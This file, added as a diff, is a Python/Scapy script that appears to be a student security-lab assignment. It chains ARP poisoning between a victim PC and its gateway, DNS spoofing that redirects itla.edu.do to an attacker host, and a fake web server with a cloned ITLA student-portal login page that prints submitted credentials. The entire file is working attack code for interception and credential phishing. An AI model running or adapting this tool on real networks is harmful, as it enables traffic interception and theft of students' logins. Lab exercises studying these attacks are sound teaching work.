@@ -1,0 +1,467 @@
+#!/usr/bin/env python3
+"""
+╔══════════════════════════════════════════════════════════════╗
+║       DNS SPOOFING LAB — GNS3 / Python + Scapy             ║
+║  Ranniel Sanchez Espinal  |  Mat. 20250889                  ║
+║                                                              ║
+║  Fases:                                                      ║
+║    1. ARP Poisoning  → MITM entre víctima y gateway         ║
+║    2. DNS Spoofing   → itla.edu.do apunta a Kali            ║
+║    3. Servidor web   → Python HTTP en puerto 80             ║
+╚══════════════════════════════════════════════════════════════╝
+
+Uso:
+    sudo python3 dns_spoof_scapy.py
+
+Dependencias:
+    pip install scapy
+"""
+
+import sys
+import signal
+import threading
+import subprocess
+import time
+import ipaddress
+from http.server import HTTPServer, BaseHTTPRequestHandler
+
+# ── Importar Scapy ────────────────────────────────────────────────────────────
+try:
+    from scapy.all import (
+        Ether, ARP, IP, UDP, DNS, DNSQR, DNSRR,
+        sendp, sniff, get_if_hwaddr, getmacbyip, conf
+    )
+    conf.verb = 0  # silenciar output de Scapy
+except ImportError:
+    print("[✗] Scapy no instalado. Ejecuta: pip install scapy")
+    sys.exit(1)
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# CONFIGURACIÓN — edita estos valores según tu laboratorio
+# ══════════════════════════════════════════════════════════════════════════════
+
+IFACE        = "eth0"               # interfaz de red de Kali
+VICTIM_IP    = "10.8.89.10"         # PC1  — VLAN 10 — /25 (gateway: 10.8.89.1)
+GATEWAY_IP   = "10.8.89.1"          # R1   — gateway VLAN 10
+KALI_IP      = "10.8.89.50"         # Kali — VLAN 10 — 255.255.255.128
+FAKE_DOMAINS = {                    # dominios a falsificar → IP de Kali
+    "itla.edu.do":     KALI_IP,
+    "www.itla.edu.do": KALI_IP,
+}
+
+# ── Info adicional del lab (referencia) ───────────────────────────────────────
+# PC1   10.8.89.10   /25  (255.255.255.128)  gw: 10.8.89.1    VLAN 10
+# Kali  10.8.89.50   /25  (255.255.255.128)  gw: 10.8.89.1    VLAN 10
+# PC3   10.8.89.130  /26  (255.255.255.192)  gw: 10.8.89.129  VLAN 20
+# ─────────────────────────────────────────────────────────────────────────────
+WEB_PORT     = 80                   # puerto del servidor web falso
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# COLORES
+# ══════════════════════════════════════════════════════════════════════════════
+
+class C:
+    RED    = "\033[0;31m"
+    GREEN  = "\033[0;32m"
+    YELLOW = "\033[1;33m"
+    CYAN   = "\033[0;36m"
+    BOLD   = "\033[1m"
+    RESET  = "\033[0m"
+
+def log(msg):  print(f"{C.GREEN}[+]{C.RESET} {msg}")
+def warn(msg): print(f"{C.YELLOW}[!]{C.RESET} {msg}")
+def err(msg):  print(f"{C.RED}[✗]{C.RESET} {msg}")
+def info(msg): print(f"{C.CYAN}[i]{C.RESET} {msg}")
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# BANNER
+# ══════════════════════════════════════════════════════════════════════════════
+
+BANNER = f"""
+{C.RED}{C.BOLD}
+  ██████╗ ███╗   ██╗███████╗    ███████╗██████╗  ██████╗  ██████╗ ███████╗
+  ██╔══██╗████╗  ██║██╔════╝    ██╔════╝██╔══██╗██╔═══██╗██╔═══██╗██╔════╝
+  ██║  ██║██╔██╗ ██║███████╗    ███████╗██████╔╝██║   ██║██║   ██║█████╗
+  ██║  ██║██║╚██╗██║╚════██║    ╚════██║██╔═══╝ ██║   ██║██║   ██║██╔══╝
+  ██████╔╝██║ ╚████║███████║    ███████║██║     ╚██████╔╝╚██████╔╝██║
+  ╚═════╝ ╚═╝  ╚═══╝╚══════╝    ╚══════╝╚═╝      ╚═════╝  ╚═════╝ ╚═╝
+{C.RESET}
+{C.CYAN}  Laboratorio GNS3 — ARP Poisoning + DNS Spoofing con Scapy{C.RESET}
+{C.YELLOW}  Ranniel Sanchez Espinal | Mat. 20250889{C.RESET}
+"""
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# UTILIDADES DE RED
+# ══════════════════════════════════════════════════════════════════════════════
+
+def get_mac(ip: str) -> str:
+    """Resuelve la MAC de una IP via ARP request."""
+    mac = getmacbyip(ip)
+    if not mac:
+        raise RuntimeError(f"No se pudo obtener la MAC de {ip}. ¿Está activo?")
+    return mac
+
+
+def enable_forwarding():
+    """Habilita el reenvío de paquetes IP para no cortar el tráfico real."""
+    with open("/proc/sys/net/ipv4/ip_forward", "w") as f:
+        f.write("1\n")
+    log("IP forwarding habilitado")
+
+
+def disable_forwarding():
+    with open("/proc/sys/net/ipv4/ip_forward", "w") as f:
+        f.write("0\n")
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# FASE 1 — ARP POISONING
+# ══════════════════════════════════════════════════════════════════════════════
+
+class ArpPoisoner:
+    """
+    Envía paquetes ARP Reply falsos en ambas direcciones:
+      • A la víctima:  "el gateway soy yo (Kali)"
+      • Al gateway:    "la víctima soy yo (Kali)"
+
+    Paquete ARP construido manualmente con Scapy:
+        Ether(dst=<mac_destino>) /        ← frame L2
+        ARP(op=2,                          ← op=2 = ARP Reply
+            pdst=<ip_destino>,
+            hwdst=<mac_destino>,
+            psrc=<ip_que_suplantamos>,
+            hwsrc=<nuestra_mac>)           ← MAC falsa = nuestra MAC
+    """
+
+    def __init__(self, iface, victim_ip, gateway_ip):
+        self.iface       = iface
+        self.victim_ip   = victim_ip
+        self.gateway_ip  = gateway_ip
+        self.kali_mac    = get_if_hwaddr(iface)
+        self.victim_mac  = get_mac(victim_ip)
+        self.gateway_mac = get_mac(gateway_ip)
+        self._running    = False
+        self._thread     = None
+
+    def _build_packet(self, target_ip, target_mac, spoof_ip) -> Ether:
+        """Construye un ARP Reply: le dice a target que spoof_ip tiene nuestra MAC."""
+        return (
+            Ether(dst=target_mac) /
+            ARP(
+                op=2,                  # 1=who-has (request), 2=is-at (reply)
+                pdst=target_ip,        # IP destino del paquete ARP
+                hwdst=target_mac,      # MAC destino
+                psrc=spoof_ip,         # IP que estamos suplantando
+                hwsrc=self.kali_mac    # nuestra MAC real (envenenamos la caché)
+            )
+        )
+
+    def _poison_loop(self):
+        """Envía los paquetes ARP falsos cada 2 segundos."""
+        pkt_to_victim  = self._build_packet(self.victim_ip,  self.victim_mac,  self.gateway_ip)
+        pkt_to_gateway = self._build_packet(self.gateway_ip, self.gateway_mac, self.victim_ip)
+
+        while self._running:
+            sendp(pkt_to_victim,  iface=self.iface)
+            sendp(pkt_to_gateway, iface=self.iface)
+            time.sleep(2)
+
+    def start(self):
+        log(f"ARP Poisoning iniciado")
+        info(f"  Víctima  {self.victim_ip}  ← gateway={self.gateway_ip} tiene MAC {self.kali_mac}")
+        info(f"  Gateway  {self.gateway_ip} ← víctima={self.victim_ip} tiene MAC {self.kali_mac}")
+        self._running = True
+        self._thread  = threading.Thread(target=self._poison_loop, daemon=True)
+        self._thread.start()
+
+    def restore(self):
+        """Restaura las tablas ARP reales antes de salir."""
+        self._running = False
+        warn("Restaurando tablas ARP...")
+
+        # ARP "correcto" de vuelta a la víctima
+        pkt_victim = (
+            Ether(dst=self.victim_mac) /
+            ARP(op=2,
+                pdst=self.victim_ip,  hwdst=self.victim_mac,
+                psrc=self.gateway_ip, hwsrc=self.gateway_mac)
+        )
+        # ARP "correcto" de vuelta al gateway
+        pkt_gateway = (
+            Ether(dst=self.gateway_mac) /
+            ARP(op=2,
+                pdst=self.gateway_ip, hwdst=self.gateway_mac,
+                psrc=self.victim_ip,  hwsrc=self.victim_mac)
+        )
+        # Enviar varias veces para asegurar restauración
+        for _ in range(5):
+            sendp(pkt_victim,  iface=self.iface)
+            sendp(pkt_gateway, iface=self.iface)
+            time.sleep(0.3)
+
+        log("Tablas ARP restauradas")
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# FASE 2 — DNS SPOOFING
+# ══════════════════════════════════════════════════════════════════════════════
+
+class DnsSpoofSniffer:
+    """
+    Intercepta queries DNS UDP/53 de la víctima y responde con una IP falsa
+    antes de que llegue la respuesta real del servidor DNS.
+
+    Flujo por paquete:
+        1. sniff() captura UDP/53 con src=victim_ip
+        2. Revisamos si el dominio preguntado está en FAKE_DOMAINS
+        3. Construimos una DNS Response con la IP falsa
+        4. La enviamos directamente a la víctima
+
+    Estructura del paquete de respuesta:
+        IP(src=<dns_server>, dst=<victim>)   ← parece venir del DNS real
+        UDP(sport=53, dport=<victim_port>)
+        DNS(id=<mismo_id_query>,             ← mismo ID para que sea aceptado
+            qr=1,                            ← 1 = response
+            aa=1,                            ← authoritative answer
+            qd=<query_original>,
+            an=DNSRR(rrname=<dominio>,
+                     rdata=<ip_falsa>,
+                     ttl=300))
+    """
+
+    def __init__(self, iface, victim_ip, fake_domains: dict):
+        self.iface        = iface
+        self.victim_ip    = victim_ip
+        self.fake_domains = {d.encode(): ip for d, ip in fake_domains.items()}
+        self._thread      = None
+        self._running     = False
+
+    def _handle_packet(self, pkt):
+        """Callback invocado por sniff() para cada paquete DNS capturado."""
+
+        # Verificar que tenga capa DNS con query (qr=0)
+        if not (pkt.haslayer(DNS) and pkt[DNS].qr == 0):
+            return
+
+        query_name = pkt[DNSQR].qname  # ej: b"itla.edu.do."
+
+        # Buscar el dominio (con o sin punto final)
+        fake_ip = None
+        for domain, ip in self.fake_domains.items():
+            if query_name == domain or query_name == domain + b".":
+                fake_ip = ip
+                break
+
+        if not fake_ip:
+            return  # dominio no está en nuestra lista, no respondemos
+
+        print(f"  {C.RED}[DNS INTERCEPTADO]{C.RESET} "
+              f"{query_name.decode().strip('.')} → {fake_ip}")
+
+        # Construir respuesta DNS falsa
+        dns_response = (
+            IP(src=pkt[IP].dst, dst=pkt[IP].src) /           # invertir src/dst
+            UDP(sport=pkt[UDP].dport, dport=pkt[UDP].sport) / # invertir puertos
+            DNS(
+                id=pkt[DNS].id,      # mismo ID que la query
+                qr=1,                # es una respuesta
+                aa=1,                # authoritative
+                rd=1,                # recursion desired (copiado)
+                ra=1,                # recursion available
+                qd=pkt[DNS].qd,      # repetir la pregunta original
+                an=DNSRR(
+                    rrname=query_name,
+                    rdata=fake_ip,
+                    ttl=300
+                )
+            )
+        )
+
+        sendp(Ether() / dns_response, iface=self.iface)
+
+    def _sniff_loop(self):
+        """Captura paquetes DNS solo de la víctima."""
+        bpf_filter = f"udp port 53 and src host {self.victim_ip}"
+        sniff(
+            iface=self.iface,
+            filter=bpf_filter,
+            prn=self._handle_packet,
+            store=0,
+            stop_filter=lambda _: not self._running
+        )
+
+    def start(self):
+        log("DNS Sniffer iniciado")
+        for domain, ip in self.fake_domains.items():
+            info(f"  {domain} → {ip}")
+        self._running = True
+        self._thread  = threading.Thread(target=self._sniff_loop, daemon=True)
+        self._thread.start()
+
+    def stop(self):
+        self._running = False
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# FASE 3 — SERVIDOR WEB FALSO
+# ══════════════════════════════════════════════════════════════════════════════
+
+FAKE_PAGE = (
+    "<!DOCTYPE html><html lang=es><head><meta charset=UTF-8>"
+    "<title>ITLA - Portal Estudiantil</title>"
+    "<style>"
+    "body{font-family:Arial,sans-serif;background:#f0f2f5;margin:0}"
+    ".header{background:#003087;color:#fff;padding:20px;text-align:center}"
+    ".box{max-width:400px;margin:60px auto;background:#fff;"
+    "border-radius:8px;padding:32px}"
+    "input{width:100%;padding:10px;margin:6px 0 16px;"
+    "border:1px solid #ccc;border-radius:4px;box-sizing:border-box}"
+    "button{background:#003087;color:#fff;border:none;width:100%;"
+    "padding:12px;border-radius:4px;cursor:pointer;font-size:15px}"
+    ".note{font-size:11px;color:#999;margin-top:12px;text-align:center}"
+    "</style></head><body>"
+    "<div class=\"header\"><h1>ITLA</h1>"
+    "<p>Instituto Tecnologico de las Americas</p></div>"
+    "<div class=\"box\">"
+    "<h2 style=\"margin-top:0\">Acceso al Portal</h2>"
+    "<label>Matricula</label>"
+    "<input type=\"text\" id=\"m\" placeholder=\"Ej: 20250889\">"
+    "<label>Contrasena</label>"
+    "<input type=\"password\" id=\"p\" placeholder=\"Contrasena\">"
+    "<button onclick=\"send()\">Iniciar sesion</button>"
+    "<p class=\"note\">Sitio de demostracion - Laboratorio de Seguridad</p>"
+    "</div>"
+    "<script>"
+    "function send(){"
+    "const data={matricula:document.getElementById(\'m\').value,"
+    "password:document.getElementById(\'p\').value};"
+    "fetch(\'/login\',{method:\'POST\',headers:{\'Content-Type\':\'application/json\'},"
+    "body:JSON.stringify(data)});"
+    "alert(\'Credenciales incorrectas. Intente nuevamente.\');}"
+    "</script></body></html>"
+).encode("utf-8")
+
+
+
+class FakeHandler(BaseHTTPRequestHandler):
+    """Handler HTTP que sirve la página falsa y registra POSTs."""
+
+    def log_message(self, fmt, *args):
+        # Reemplazar el log por defecto con el nuestro
+        print(f"  {C.CYAN}[HTTP]{C.RESET} {self.address_string()} — {fmt % args}")
+
+    def do_GET(self):
+        self.send_response(200)
+        self.send_header("Content-Type", "text/html; charset=utf-8")
+        self.send_header("Content-Length", str(len(FAKE_PAGE)))
+        self.end_headers()
+        self.wfile.write(FAKE_PAGE)
+
+    def do_POST(self):
+        length = int(self.headers.get("Content-Length", 0))
+        body   = self.rfile.read(length).decode(errors="replace")
+        print(f"  {C.RED}{C.BOLD}[CREDS CAPTURADAS]{C.RESET} {self.client_address[0]} → {body}")
+        self.send_response(200)
+        self.end_headers()
+
+
+def start_web_server(port: int):
+    server = HTTPServer(("0.0.0.0", port), FakeHandler)
+    t = threading.Thread(target=server.serve_forever, daemon=True)
+    t.start()
+    log(f"Servidor web falso escuchando en puerto {port}")
+    return server
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# MAIN
+# ══════════════════════════════════════════════════════════════════════════════
+
+def validate_config():
+    """Valida que las IPs configuradas sean válidas."""
+    for name, ip in [("VICTIM_IP", VICTIM_IP),
+                     ("GATEWAY_IP", GATEWAY_IP),
+                     ("KALI_IP", KALI_IP)]:
+        try:
+            ipaddress.ip_address(ip)
+        except ValueError:
+            err(f"IP inválida en {name}: {ip}")
+            sys.exit(1)
+
+
+def main():
+    print(BANNER)
+
+    # Root check
+    import os
+    if os.geteuid() != 0:
+        err("Debe ejecutarse como root: sudo python3 dns_spoof_scapy.py")
+        sys.exit(1)
+
+    validate_config()
+
+    # Mostrar configuración activa
+    print(f"{C.BOLD}Configuración:{C.RESET}")
+    print(f"  Interfaz  : {IFACE}")
+    print(f"  Kali-1    : {KALI_IP}")
+    print(f"  Víctima   : {VICTIM_IP}")
+    print(f"  Gateway   : {GATEWAY_IP}")
+    print(f"  Dominios  : {', '.join(FAKE_DOMAINS.keys())}")
+    print()
+
+    # Resolver MACs antes de empezar
+    info("Resolviendo MACs via ARP...")
+    try:
+        victim_mac  = get_mac(VICTIM_IP)
+        gateway_mac = get_mac(GATEWAY_IP)
+    except RuntimeError as e:
+        err(str(e))
+        sys.exit(1)
+
+    info(f"  {VICTIM_IP}  → {victim_mac}")
+    info(f"  {GATEWAY_IP} → {gateway_mac}")
+    print()
+
+    # Iniciar componentes
+    enable_forwarding()
+    web_server = start_web_server(WEB_PORT)
+    poisoner   = ArpPoisoner(IFACE, VICTIM_IP, GATEWAY_IP)
+    sniffer    = DnsSpoofSniffer(IFACE, VICTIM_IP, FAKE_DOMAINS)
+
+    # Manejo de Ctrl+C
+    def shutdown(sig, frame):
+        print()
+        warn("Deteniendo ataque...")
+        sniffer.stop()
+        poisoner.restore()
+        disable_forwarding()
+        web_server.shutdown()
+        log("Limpieza completada. Saliendo.")
+        sys.exit(0)
+
+    signal.signal(signal.SIGINT,  shutdown)
+    signal.signal(signal.SIGTERM, shutdown)
+
+    # Arrancar el ataque
+    poisoner.start()
+    time.sleep(2)   # dar tiempo al ARP de propagarse
+    sniffer.start()
+
+    print()
+    print(f"{C.GREEN}{C.BOLD}══════════════════════════════════════════{C.RESET}")
+    print(f"{C.GREEN}{C.BOLD}  ATAQUE ACTIVO — Presiona Ctrl+C para salir{C.RESET}")
+    print(f"{C.GREEN}{C.BOLD}══════════════════════════════════════════{C.RESET}")
+    print()
+    info(f"Esperando queries DNS de {VICTIM_IP}...")
+    print()
+
+    # Mantener el hilo principal vivo
+    signal.pause()
+
+
+if __name__ == "__main__":
+    main()
